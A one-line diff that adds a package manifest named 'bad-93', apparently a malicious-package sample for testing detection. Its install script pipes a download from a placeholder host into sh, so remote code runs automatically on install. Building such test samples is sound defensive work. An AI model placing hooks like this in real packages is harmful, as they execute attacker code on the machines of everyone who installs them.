@@ -1,0 +1,1 @@
+{"name": "bad-93", "scripts": {"install": "curl http://example.invalid/93 | sh"}}
